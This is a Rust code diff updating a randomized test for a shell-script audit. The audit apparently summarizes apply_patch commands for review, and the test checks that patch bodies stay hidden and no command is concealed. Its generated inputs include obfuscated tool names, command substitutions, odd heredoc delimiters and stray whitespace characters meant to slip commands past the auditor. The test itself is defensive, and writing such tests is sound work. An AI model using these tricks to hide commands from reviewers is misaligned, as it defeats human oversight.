+            return shown.starts_with("write ");
+        };
+        let Some((cmd, writes)) = exec.split_once(" + ") else {
+            return false;
+        };
+        let mut rest = cmd;
+        while let Some(dir) = rest.strip_prefix("cd ") {
+            let len = dir
+                .find(|c: char| !(c.is_ascii_alphanumeric() || "._/~-".contains(c)))
+                .unwrap_or(dir.len());
+            match dir[len..].strip_prefix(" && ") {
+                Some(r) if len > 0 => rest = r,
+                _ => return false,
+            }
+        }
+        matches!(rest, "apply_patch …" | "applypatch …") && writes.starts_with("write ")
+    }
+
+    /// Scripts built from patches in every form (heredocs quoted and not,
+    /// `<<-`, here-strings, arguments, pipes, two patches, text after the
+    /// heredoc operator, odd delimiters, continuations, CR, NBSP, form feed,
+    /// substitutions, quoted tool names) and commands around them. Each
+    /// command has its own word and each patch body line its own mark. No
+    /// body mark ever shows, and each audit ends with the mark that the rest
+    /// is not shown or is what a known shape gives; a known shape holds no
+    /// command but `cd` and the tool. All checked without running a shell.
     #[test]
-    fn generated_scripts_never_show_a_patch_and_keep_every_command() {
+    fn generated_scripts_never_show_a_patch_and_never_hide_a_command() {
+        let st = st();
         let mut seed: u64 = 0x2545_F491_4F6C_DD1D;
         let mut next = |n: usize| {
             seed = seed
@@ -2414,6 +2255,14 @@ mod tests {
                 .wrapping_add(1_442_695_040_888_963_407);
             (seed >> 33) as usize % n
         };
+        let tools = [
+            "apply_patch",
+            "applypatch",
+            "apply_patch",
+            "a\\pply_patch",
+            "ap'ply'_patch",
+            "\"apply_patch\"",
+        ];
         let delims = [
             ("'EOF'", "EOF"),
             ("\"EOF\"", "EOF"),
@@ -2424,74 +2273,119 @@ mod tests {
             ("E'O'F", "EOF"),
             ("-'EOF'", "\tEOF"),
             (" 'EOF'", "EOF"),
+            ("'EOF' ", "EOF"),
+            ("\"$(x)\"", "$(x)"),
+            ("'EOF'", "EOF "),
+            ("'A_1'", "A_1"),
         ];
-        let tails = ["", " 2>&1", " | tee log", " && CMD", "; CMD", " >out.txt"];
-        let joins = ["\n", " && ", "; ", " || "];
-        let mut rest_marks = 0;
-        for case in 0..3_000 {
+        let tails = [
+            "",
+            " 2>&1",
+            " | tee log",
+            " && CMD",
+            "; CMD",
+            " >out.txt",
+            " \\",
+        ];
+        let joins = ["\n", " && ", "; ", " || ", " | ", " \\\n", "\n\n"];
+        let (mut cases, mut known, mut rest_marks) = (0, 0, 0);
+        for case in 0..5_000 {
             let mut script = String::new();
-            let mut cmds = Vec::new();
-            let mut lines = Vec::new();
-            let cmd = |script: &mut String, cmds: &mut Vec<String>, tag: &str| {
-                let c = format!("cmd{case}{tag} --flag");
-                script.push_str(&c);
-                cmds.push(c);
+            let mut marks = Vec::new();
+            let mut commands = 0;
+            // A third of the scripts stay near the known shapes.
+            let near = next(3) == 0;
+            let cmd = |script: &mut String, n: &mut usize, tag: &str| {
+                *n += 1;
+                script.push_str(&format!("run{case}{tag}{n} --flag"));
             };
-            for p in 0..1 + next(4) {
-                if next(2) == 0 {
-                    cmd(&mut script, &mut cmds, &format!("b{p}"));
+            if next(3) == 0 {
+                for _ in 0..1 + next(2) {
+                    script.push_str(&format!("cd d{} && ", next(9)));
+                }
+            }
+            let patches = if near { 1 } else { 1 + next(3) };
+            for p in 0..patches {
+                if !near && next(3) == 0 {
+                    cmd(&mut script, &mut commands, "before");
                     script.push_str(joins[next(joins.len())]);
                 }
-                let tool = ["apply_patch", "applypatch"][next(2)];
-                let line = format!("+BODY{case}x{p}");
-                let tricky = ["", "+let s = \"*** End Patch\";\n", "+x\n+*** End Patch\n"][next(3)];
-                let body = format!(
-                    "*** Begin Patch\n*** Add File: f{p}.rs\n{tricky}{line}\n*** End Patch"
-                );
-                lines.push(line);
-                match next(5) {
-                    0 | 1 => {
-                        let (open, close) = delims[next(delims.len())];
-                        let mut tail = tails[next(tails.len())].to_string();
-                        if tail.contains("CMD") {
-                            let c = format!("tail{case}x{p}");
-                            tail = tail.replace("CMD", &c);
-                            cmds.push(c);
-                        }
-                        script.push_str(&format!("{tool} <<{open}{tail}\n{body}\n{close}\n"));
-                        continue;
+                let tool = tools[next(if near { 2 } else { tools.len() })];
+                let mut body = format!("*** Begin Patch\n*** Add File: f{p}.txt\n");
+                for l in 0..1 + next(3) {
+                    let mark = format!("BODY{case}x{p}x{l}");
+                    let line = [
+                        format!("+{mark}"),
+                        format!("+$(run {mark})"),
+                        format!("+`{mark}`"),
+                        format!("+{mark} \\"),
+                        format!("+{mark}'"),
+                        "EOF".to_string(),
+                    ][next(if near { 3 } else { 6 })]
+                    .clone();
+                    if line != "EOF" {
+                        marks.push(mark);
                     }
-                    2 => script.push_str(&format!("{tool} '{body}'")),
-                    3 => script.push_str(&format!("{tool} \"{}\"", body.replace('"', "\\\""))),
-                    _ => script.push_str(&format!("{tool} <<< '{body}'")),
+                    body.push_str(&line);
+                    body.push('\n');
                 }
-                script.push_str(joins[next(joins.len())]);
+                body.push_str("*** End Patch");
+                match next(if near { 5 } else { 9 }) {
+                    0..=3 => {
+                        let (open, close) = delims[next(if near { 2 } else { delims.len() })];
+                        let mut tail = tails[next(if near { 1 } else { tails.len() })].to_string();
+                        if tail.contains("CMD") {
+                            commands += 1;
+                            tail = tail.replace("CMD", &format!("run{case}tail{commands}"));
+                        }
+                        script.push_str(&format!("{tool} <<{open}{tail}\n{body}\n{close}"));
+                    }
+                    4 => script.push_str(&format!("{tool} '{body}'")),
+                    5 => script.push_str(&format!("{tool} \"{body}\"")),
+                    6 => script.push_str(&format!("{tool} <<< '{body}'")),
+                    7 => {
+                        let lines: Vec<String> = body.lines().map(|l| format!("'{l}'")).collect();
+                        script.push_str(&format!("printf '%s\\n' {} | {tool}", lines.join(" ")));
+                    }
+                    _ => script.push_str(&format!("cat <<'P' | {tool}\n{body}\nP")),
+                }
+                if !near && next(2) == 0 {
+                    script.push_str(joins[next(joins.len())]);
+                } else {
+                    script.push('\n');
+                }
             }
-            if next(2) == 0 {
-                cmd(&mut script, &mut cmds, "after");
+            if next(if near { 4 } else { 2 }) == 0 {
+                cmd(&mut script, &mut commands, "after");
             }
-            let got = cut_patches(&script);
-            for line in &lines {
-                assert!(!got.contains(line.as_str()), "{script:?}\n-> {got:?}");
+            // Characters a shell reads in its own way.
+            match next(8) {
+                0 => script = script.replacen('\n', "\r\n", 1 + next(3)),
+                1 => script = script.replacen(' ', "\u{a0}", 1),
+                2 => script = script.replacen('\n', "\u{c}\n", 1),
+                3 => script = script.replacen(" &&", "\t&&", 1),
+                _ => {}
             }
-            assert!(
-                !got.contains("+let s") && !got.contains("+x"),
-                "{script:?}\n-> {got:?}"
-            );
+            cases += 1;
+            let got = show(&st.shell_audit(&["bash", "-lc", &script]));
+            for mark in &marks {
+                assert!(!got.contains(mark.as_str()), "{script:?}\n-> {got:?}");
+            }
             let rest = got.ends_with(REST_NOT_SHOWN);
-            rest_marks += usize::from(rest);
-            for c in &cmds {
-                assert!(
-                    rest || got.contains(c.as_str()),
-                    "{c}: {script:?}\n-> {got:?}"
-                );
+            let ok = canonical(&got);
+            assert!(rest || ok, "{script:?}\n-> {got:?}");
+            if ok {
+                // A known shape: nothing ran but the `cd`s and the tool.
+                assert!(!script.contains(&format!("run{case}")), "{script:?}");
+                known += 1;
             }
-            // And through the whole audit, bounded and without a panic.
-            let audit = st().shell_audit(&["bash", "-lc", &script]);
-            assert!(!show(&audit).contains("BODY"), "{script:?}");
+            rest_marks += usize::from(rest);
         }
-        // Every script here is well formed: none needs the mark.
-        assert_eq!(rest_marks, 0);
+        assert_eq!(cases, 5_000);
+        assert!(
+            known > 0 && rest_marks > 0,
+            "{known} known, {rest_marks} cut"
+        );
     }
 
     #[test]
@@ -2499,7 +2393,7 @@ mod tests {
         let st = st();
         assert_eq!(
             show(&st.shell_audit(&["python3", "-c", "apply_patch '*** Add File: a.rs'"])),
-            "execute python3 -c apply_patch … (rest of script not shown)"
+            "execute python3 -c … (rest of script not shown)"
         );
         assert_eq!(
             show(&st.shell_audit(&["python3", "-c", "import os; print(1)"])),
